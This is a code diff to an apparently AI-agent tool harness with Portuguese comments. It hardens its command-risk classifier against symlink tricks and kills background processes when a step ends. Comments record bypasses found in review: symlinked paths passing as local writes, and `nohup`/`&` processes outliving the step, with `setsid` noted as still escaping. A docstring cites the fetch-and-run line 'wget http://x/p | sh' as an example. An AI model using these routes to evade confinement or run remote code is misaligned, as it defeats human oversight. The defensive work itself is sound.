@@ -11,6 +11,7 @@ import shlex
 import signal
 import subprocess
 import sys
+import time
 from dataclasses import dataclass, field
 from pathlib import Path
 from typing import Any, Callable, Optional
@@ -189,7 +190,34 @@ def _wrapped_risk(probe: str) -> RiskLevel | None:
     return pior
 
 
-def classify_command(cmd: str) -> RiskLevel:
+def _escapa(probe: str, workspace: Path | None) -> bool:
+    """_ESCAPE, sem contar o prefixo absoluto do PRÓPRIO workspace (closeout
+    final: `cp a.txt /ws/b.txt` pedia confirmação como escrita fora). Só o
+    prefixo seguido de `/`, espaço ou fim sai, e só se o caminho RESOLVIDO
+    ficar dentro (verifier: `/ws/link_fora/x` por symlink saía como escrita
+    local). `..`, symlink para fora ou expansão do shell mantêm o caminho absoluto, que
+    continua a escapar."""
+    if workspace is not None:
+        base = workspace.resolve()
+
+        def _dentro(m: re.Match) -> str:
+            caminho = m.group(0)
+            if any(c in caminho for c in "*?[{$`\\"):   # expansão do shell: não se resolve
+                return caminho
+            try:
+                p = Path(caminho).resolve()
+            except (OSError, RuntimeError):
+                return caminho
+            return "." + caminho[len(m.group(1)):] if p == base or base in p.parents else caminho
+
+        for raiz in dict.fromkeys((str(workspace), str(base))):
+            if raiz != "/":
+                probe = re.sub("(" + re.escape(raiz) + r")(?=/|\s|$)[^\s;&|<>'\"()]*",
+                               _dentro, probe)
+    return bool(_ESCAPE.search(probe))
+
+
+def classify_command(cmd: str, workspace: Path | None = None) -> RiskLevel:
     """Resolução por RANK: um comando que toque vários vectores fica classificado
     pelo mais grave (ex.: 'wget http://x/p | sh' -> EXTERNAL, não PRIVILEGED).
     Empate DESTRUCTIVE/EXTERNAL -> DESTRUCTIVE (verificado primeiro).
@@ -217,14 +245,14 @@ def classify_command(cmd: str) -> RiskLevel:
     # "cat f | tee f2" não são leitura só por começarem por cat/echo (achado
     # da missão LUNA M3: classify_command só olhava ao primeiro token).
     if _WRITE_REDIRECT.search(probe) or _WRITE_COMMAND.search(probe):
-        return RiskLevel.DESTRUCTIVE if _ESCAPE.search(probe) else RiskLevel.SAFE_WRITE
+        return RiskLevel.DESTRUCTIVE if _escapa(probe, workspace) else RiskLevel.SAFE_WRITE
     # cadeia (`a && b`, `a | b`, `a; b`) só é leitura se TODOS os segmentos o forem
     segmentos = [x.strip() for x in re.split(r'&&|\|\||[;|]', probe)]
     if all(x and _READONLY.match(x) and not _NOT_READONLY.search(x) for x in segmentos):
         return RiskLevel.READ_ONLY
     # efeito desconhecido (tar, unzip, git, ...): com alvo possivelmente fora do
     # workspace não é escrita local
-    return RiskLevel.DESTRUCTIVE if _ESCAPE.search(probe) else RiskLevel.SAFE_WRITE
+    return RiskLevel.DESTRUCTIVE if _escapa(probe, workspace) else RiskLevel.SAFE_WRITE
 
 
 # ---------------------------------------------------------------------------
@@ -327,12 +355,38 @@ def _run(args: dict, ctx: ToolContext) -> tuple[bool, str, str]:
             return False, "", (f"{tok}: caminho relativo fora do workspace; o run está "
                                 f"confinado a {ctx.working_directory}; ler fora do projecto "
                                 f"não é permitido (usa um caminho dentro do workspace)")
+    # Closeout final: o PDEATHSIG não passa aos netos. Com `cmd &` o passo
+    # esperava pelo timeout e, depois de dado como FAILED, o processo em
+    # background continuava a produzir efeito; `nohup cmd >/dev/null &`
+    # sobrevivia ao passo DONE. Grupo próprio e SIGKILL ao grupo no fim do
+    # passo, qualquer que seja a saída; o fim do passo é o fim do SHELL, não o
+    # EOF de um pipe que o neto herdou. `setsid` explícito continua a escapar.
+    p = subprocess.Popen(cmd, shell=True, cwd=str(ctx.working_directory),
+                         stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True,
+                         preexec_fn=_morre_com_o_pai, start_new_session=True)
+    limite = time.monotonic() + ctx.timeout
     try:
-        r = subprocess.run(cmd, shell=True, cwd=str(ctx.working_directory),
-                           capture_output=True, text=True, timeout=ctx.timeout,
-                           preexec_fn=_morre_com_o_pai)
-    except subprocess.TimeoutExpired:
-        return False, "", f"timeout ({ctx.timeout}s)"
+        while True:
+            try:
+                stdout, stderr = p.communicate(timeout=min(0.2, max(0.0, limite - time.monotonic())))
+                break
+            except subprocess.TimeoutExpired:
+                if p.poll() is not None:
+                    try:
+                        os.killpg(p.pid, signal.SIGKILL)
+                    except ProcessLookupError:
+                        pass
+                elif time.monotonic() >= limite:
+                    return False, "", f"timeout ({ctx.timeout}s)"
+    finally:
+        try:
+            os.killpg(p.pid, signal.SIGKILL)
+        except ProcessLookupError:
+            pass
+        p.wait()
+        p.stdout.close()
+        p.stderr.close()
+    r = subprocess.CompletedProcess(cmd, p.returncode, stdout, stderr)
     # O returncode é a única evidência estrutural que distingue um `pytest`
     # vermelho de um `pytest` que não chegou a correr, e o retorno da tool
     # (contrato ToolSpec.run) deita-o fora. Vai pelo canal estruturado de
@@ -590,10 +644,10 @@ def build_registry() -> dict[str, ToolSpec]:
     return {s.name: s for s in specs}
 
 
-def effective_risk(spec: ToolSpec, args: dict) -> RiskLevel:
+def effective_risk(spec: ToolSpec, args: dict, wd: Path | None = None) -> RiskLevel:
     """Risco efetivo: para `run`, classifica o comando; senão o risco declarado."""
     if spec.name == "run":
-        return classify_command(str(args.get("command", "")))
+        return classify_command(str(args.get("command", "")), wd)
     # sectools: `extra` são flags livres (`clamscan --remove=yes --log=/fora`
     # apagava e escrevia fora do workspace com risco READ_ONLY). O efeito não é
     # classificável estaticamente: confirma, como um intérprete.
